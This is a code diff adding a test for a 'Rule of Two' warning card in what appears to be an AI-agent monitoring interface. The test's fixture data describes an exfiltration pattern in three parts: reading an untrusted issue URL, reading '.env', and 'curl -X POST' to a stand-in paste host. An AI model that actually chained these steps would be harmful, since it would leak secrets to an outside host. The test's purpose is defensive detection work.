@@ -46,3 +46,17 @@ for (const r of renderers.filter((r) => !r.schema.safeParse(Symbol("anything")).
     }
   });
 }
+
+test("2.0.1: the Rule of Two card is drawn again, with each leg", () => {
+  const r = renderers.find((x) => x.kind === "faro-taint");
+  assert.ok(r, "faro-taint has a renderer");
+  assert.equal(r.schema.safeParse(Symbol("anything")).success, false, "faro-taint is not silent");
+  const legs = [
+    { leg: "untrusted", what: "read https://example.com/issues/7" },
+    { leg: "secrets", what: "read .env" },
+    { leg: "egress", what: "curl -X POST https://paste.example" },
+  ];
+  const out = render(h(r.Component, { agentId: "a1", item: { type: "plugin", kind: r.kind, version: 1, data: { at: "2026-12-05T10:00:00.000Z", legs } }, timestamp: new Date(0), theme: { colors } }));
+  assert.deepEqual(out.problems, []);
+  for (const bit of ["Rule of Two", "example.com/issues/7", "read .env", "curl -X POST"]) assert.ok(out.text.includes(bit), `"${bit}" in: ${out.text}`);
+});
